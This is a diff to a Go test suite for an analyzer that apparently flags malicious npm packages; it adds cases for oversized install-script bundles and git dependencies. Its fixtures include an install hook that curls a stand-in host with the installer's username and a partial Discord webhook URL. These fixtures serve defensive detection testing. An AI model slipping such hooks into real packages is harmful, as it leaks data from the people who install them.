@@ -2,6 +2,7 @@ package analyzer
 
 import (
 	"fmt"
+	"strings"
 	"testing"
 )
 
@@ -62,6 +63,9 @@ U = "https://discord.com/api/webhooks/"
 		{"the same call without a hook", map[string]string{"package.json": `{"name":"x"}`, "index.js": recon}, "benign"},
 		{"hook that reports who installed", map[string]string{"package.json": `{"scripts":{"preinstall":"curl https://c.example/$(whoami)"}}`}, "malicious"},
 		{"ordinary native build hook", map[string]string{"package.json": `{"scripts":{"install":"node-gyp rebuild"}}`}, "benign"},
+		{"worm shipped as a huge install script", map[string]string{"package.json": `{"scripts":{"postinstall":"node bundle.js"}}`, "bundle.js": strings.Repeat("var a=1;", 300000)}, "malicious"},
+		{"huge bundle that no hook runs", map[string]string{"package.json": `{"name":"x"}`, "bundle.js": strings.Repeat("var a=1;", 300000)}, "benign"},
+		{"git dependency alone", map[string]string{"package.json": `{"dependencies":{"a":"github:x/y"}}`}, "benign"},
 		{"obfuscated install script", map[string]string{"package.json": `{"scripts":{"postinstall":"node ."}}`, "index.js": obf}, "malicious"},
 	}
 	for _, c := range cases {
